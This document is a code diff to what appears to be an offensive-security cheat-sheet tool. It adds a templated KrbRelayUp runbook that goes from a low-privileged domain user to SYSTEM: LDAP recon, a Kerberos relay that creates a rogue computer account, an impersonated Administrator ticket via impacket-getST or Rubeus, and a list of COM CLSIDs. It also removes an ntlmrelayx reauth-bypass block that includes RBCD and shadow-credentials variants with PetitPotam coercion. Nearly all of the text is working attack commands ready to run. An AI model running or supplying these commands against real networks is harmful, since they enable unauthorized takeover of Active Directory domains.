@@ -117,6 +117,51 @@ responder -I {{NIC}} -Pv
                 code: ``,
                 command_list: [
                     {
+                        "description": "krbrelayup.exe (low-lever user > local admin)",
+                        "command":`# ============================================================
+# KrbRelayUp - local privesc to SYSTEM
+# https://github.com/Dec0ne/KrbRelayUp
+# ============================================================
+# Requirements:
+#   - Low-priv domain user shell on a domain-joined member server/workstation
+#   - LDAP signing NOT enforced on DC (default on Server 2019 and older)
+#   - RBCD method:    MachineAccountQuota >= 1 (default = 10)
+#   - ADCS method:    <TODO>
+#   - Does NOT work on domain controllers
+# ============================================================
+
+# 1. Recon - LDAP signing + MachineAccountQuota
+nxc ldap {{RHOST}}
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M maq
+
+# 2. KrbRelayUp - createNewComputerAccount (RBCD - Windows host)
+.\\KrbRelayUp.exe relay -d {{DOMAIN}}.{{ROOTDNS}} -dc {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -cn KRBRELAYUP -cp "gE4@wY3#qC9-fB6=" -cls 4991d34b-80a1-4291-83b6-3328366b9097 -CreateNewComputerAccount
+
+# 3. Request TGT
+# From Kali (impacket-getST)
+impacket-getST -spn 'cifs/{{MACHINE-HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' -impersonate Administrator -dc-ip {{RHOST}} '{{DOMAIN}}.{{ROOTDNS}}/KRBRELAYUP$:gE4@wY3#qC9-fB6='
+
+# From Windows (rubeus.exe - tobetested)
+Rubeus.exe s4u /user:KRBRELAYUP$ /password:'gE4@wY3#qC9-fB6=' /impersonateuser:Administrator /msdsspn:cifs/{{MACHINE-HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} /domain:{{DOMAIN}}.{{ROOTDNS}} /dc:{{RHOST}} /ptt
+
+# 4. Use the TGT
+export KRB5CCNAME=*.ccache
+
+##### Possible CLS-id's #####
+# d99e6e74-fc88-11d0-b498-00a0c90312f3 - Firewall mgr
+# 4991d34b-80a1-4291-83b6-3328366b9097 - BITSv1
+# 90f18417-f0f1-484e-9d3c-59dceee5dbd8 - ActiveX Installer
+# 354ff91b-5e49-4bdc-a8e6-1cb6c6877182 - SPPUIObjectInteractive
+# 03837546-098b-11d8-9414-505054503030 - ServerDataCollectorSet`
+                    },
+                    {
+                        "description":"Coerce NTLMv2 - local users ",
+                        "command":`# Requirements
+# local shell (low-priv user)
+
+`
+                    },
+                    {
                         "description": "SMB relay (SMB signing not enforced)",
                         "command": `# Requirements:
 # Your machine is on the internal AD network
@@ -159,20 +204,7 @@ bloodyAD -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}.{{ROOTDNS}}' --host 
 python3 krbrelayx.py -t smb://{{RHOST}} --reauth-bypass '{{DOMAIN}}.{{ROOTDNS}}/{{USERNAME}}:{{PASSWORD}}'
 
 # 5. Coerce the target (forcefully authenticate)
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p {{PASSWORD}} -M coerce_plus -o LISTENER="$NAME" M=Petitpotam`
-                    },                    {
-                        "description": "SMB relay (SMB signing enforced - SEPT 2026 - ntlmrelayx)",
-                        "command": `# 1a - smb relay with reauth bypass (defeats enforced smb signing)
-impacket-ntlmrelayx -t smb://{{RHOST}} -smb2support --reauth-bypass '{{DOMAIN}}/{{USERNAME}}:{{PASSWORD}}'
-
-# 1b - ldap + resource-based constrained delegation (rbcd)
-impacket-ntlmrelayx -t ldap://{{RHOST}} -smb2support --reauth-bypass '{{DOMAIN}}/{{USERNAME}}:{{PASSWORD}}' --delegate-access
-
-# 1c - ldap + shadow credentials
-impacket-ntlmrelayx -t ldap://{{RHOST}} -smb2support --reauth-bypass '{{DOMAIN}}/{{USERNAME}}:{{PASSWORD}}' --shadow-credentials
-
-# 2a - coerce with all methods, stop on first success
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M coerce_plus -o LISTENER={{LHOST}}`
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M coerce_plus -o LISTENER="$NAME" M=Petitpotam`
                     },
                     {
                         "description": "LDAP(s) coercion relay",
